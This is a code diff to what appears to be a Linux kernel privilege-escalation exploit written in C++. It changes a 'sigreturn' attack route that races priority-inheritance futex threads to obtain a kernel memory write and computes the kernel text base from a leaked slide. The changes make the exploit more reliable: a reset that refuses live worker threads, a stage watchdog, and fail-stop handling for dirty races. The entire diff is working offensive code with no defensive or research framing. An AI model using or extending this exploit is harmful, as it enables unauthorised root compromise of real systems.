@@ -40,8 +40,8 @@ namespace lsprivilege::route::sigreturn_stack {
                    layout.noop_llseek_off.has_value();
         }
 
-        [[maybe_unused]] bool layout_equal(const profile::SigreturnLayout &a,
-                                          const profile::SigreturnLayout &b) noexcept {
+        bool layout_equal(const profile::SigreturnLayout &a,
+                          const profile::SigreturnLayout &b) noexcept {
             return a.waiter_off == b.waiter_off &&
                    a.probe_low == b.probe_low &&
                    a.probe_high == b.probe_high &&
@@ -499,16 +499,15 @@ namespace lsprivilege::route::sigreturn_stack {
             return false;
         }
 
-        bool store_runtime_state(const profile::TargetProfile &profile,
+        /* Only called after sigreturn_prepare() confirmed the layout is not
+         * published yet; publishing again with a different geometry is the
+         * route's step-31 rejection. */
+        void store_runtime_state(const profile::TargetProfile &profile,
                                  const profile::SigreturnLayout &layout) {
-            if (state().layout_published.load(std::memory_order_acquire)) {
-                return layout_equal(state().layout, layout);
-            }
             state().layout = layout;
             state().image_base =
                     profile.image_text_base(kernel::KIMAGE_TEXT_BASE) + state().slide;
             state().layout_published.store(true, std::memory_order_release);
-            return true;
         }
     } // namespace
 
@@ -648,7 +647,7 @@ namespace lsprivilege::route::sigreturn_stack {
             return false;
         }
         state().slide = *slide;
-        if (!store_runtime_state(session.profile, layout)) return false;
+        store_runtime_state(session.profile, layout);
         pr_success("sigreturn slide=%016zx text_base=%016zx\n",
                    static_cast<size_t>(state().slide),
                    static_cast<size_t>(state().image_base));
@@ -714,10 +713,17 @@ namespace lsprivilege::route {
     }
 
     namespace {
-        /* Local race lifecycle: the sigreturn module starts the same
-         * owner/consumer workers but owns the trigger and join order, so the
-         * generic run_main_route_threads stays byte-identical. */
+        /* The sigreturn middleware owns its starter because the generic
+         * run_main_route_threads must stay byte-identical in the shape gate.
+         * This reset mirrors PiRace::reset and adds the same live-worker
+         * refusal; the caller turns a refusal or a dirty route into
+         * fail_stop_dirty_race, matching the generic entry. */
         void reset_sigreturn_race(race::PiRace &race) {
+            if (race.waiter_owner.joinable() || race.owner_owner.joinable() ||
+                race.consumer_owner.joinable()) {
+                support::fail_stop_dirty_race("sigreturn reset with live PI workers",
+                                              EBUSY);
+            }
             race.wait_futex = 0;
             race.target_futex = 0;
             race.chain_futex = 0;
@@ -741,6 +747,8 @@ namespace lsprivilege::route {
             race.route_status = RouteStatus{.code = ROUTE_RETRYABLE};
         }
 
+        /* Trigger only: PiRace::run() would degrade a channel-reuse write
+         * (zero consumer calls) to retryable through outcome_with_counters. */
         RouteStatus trigger_sigreturn_race(race::PiRace &race,
                                            const profile::TargetProfile &profile) {
             while (!race.waiter_waiting.load() || !race.owner_started.load()) {
@@ -764,19 +772,68 @@ namespace lsprivilege::route {
             }
             return race.route_status;
         }
+
+        /* Conservative ceiling for one middleware write. The route itself is
+         * bounded by race_route_done_timeout_ms; this covers a join that never
+         * returns after the route reported. A dirty race stops the process,
+         * exactly like the generic entry, so the ceiling only guards the
+         * userspace teardown. */
+        constexpr int32_t kStageWatchdogSeconds = 600;
+        constexpr int32_t kWatchdogPollMs = 100;
+
+        struct StageWatchdog final {
+            std::atomic<int32_t> done{0};
+            support::PthreadOwner owner;
+
+            StageWatchdog() noexcept = default;
+
+            ~StageWatchdog() noexcept {
+                done.store(1, std::memory_order_relaxed);
+                if (owner.joinable()) (void) owner.join();
+            }
+
+            static void *run(void *argument) {
+                auto *state = static_cast<std::atomic<int32_t> *>(argument);
+                constexpr int32_t kSleeps =
+                        kStageWatchdogSeconds * (1000 / kWatchdogPollMs);
+                for (int32_t i = 0; i < kSleeps; i++) {
+                    if (state->load(std::memory_order_relaxed)) return nullptr;
+                    usleep(kWatchdogPollMs * 1000);
+                }
+                if (!state->load(std::memory_order_relaxed)) {
+                    support::fail_stop_dirty_race("sigreturn stage watchdog",
+                                                  ETIMEDOUT);
+                }
+                return nullptr;
+            }
+
+            [[nodiscard]] bool arm() noexcept {
+                return owner.start(run, &done) == 0;
+            }
+        };
     } // namespace
 
     Status sigreturn_attack_write(session::ExploitSession &exploit_session,
                                   const memory::WriteRequest &request) {
         race::PiRace &race = exploit_session.race;
+        /* reset_sigreturn_race refuses a live pair and restores every latch;
+         * it terminates the process itself instead of returning a half-reset
+         * race. */
         reset_sigreturn_race(race);
         race.request = &request;
+        StageWatchdog watchdog;
+        if (!watchdog.arm()) {
+            pr_warning("sigreturn stage watchdog unavailable; no join ceiling\n");
+        }
         int32_t error = race.consumer_owner.start(race::consumer_thread, &race);
         if (error == 0) error = race.owner_owner.start(race::owner_thread, &race);
         if (error == 0)
             error = race.waiter_owner.start(sigreturn_stack::sigreturn_waiter_thread,
                                             &race);
         if (error) {
+            if (race.route_status.code == ROUTE_DIRTY_FAILURE) {
+                support::fail_stop_dirty_race("sigreturn PI worker startup", error);
+            }
             pr_warning("sigreturn PI thread creation failed errno=%d\n", error);
             race.consumer_stop.store(1);
             race.owner_stop.store(1);
@@ -784,7 +841,11 @@ namespace lsprivilege::route {
             if (race.consumer_owner.joinable()) (void) race.consumer_owner.join();
             return false;
         }
-        RouteStatus status = trigger_sigreturn_race(race, exploit_session.profile);
+        const RouteStatus status = trigger_sigreturn_race(race, exploit_session.profile);
+        if (status.code == ROUTE_DIRTY_FAILURE) {
+            support::fail_stop_dirty_race("sigreturn route_done deadline",
+                                          status.error_number);
+        }
         race.consumer_stop.store(1);
         race.owner_stop.store(1);
         const int32_t waiter_error =
@@ -796,11 +857,7 @@ namespace lsprivilege::route {
         const int32_t join_error =
                 waiter_error ? waiter_error : (owner_error ? owner_error : consumer_error);
         if (join_error != 0) {
-            pr_warning("sigreturn PI worker join errno=%d\n", join_error);
-            status.code = ROUTE_DIRTY_FAILURE;
-            status.error_number = join_error;
-            status.kernel_disarmed = 0;
-            return false;
+            support::fail_stop_dirty_race("sigreturn PI worker join", join_error);
         }
         return status.code == ROUTE_OK;
     }
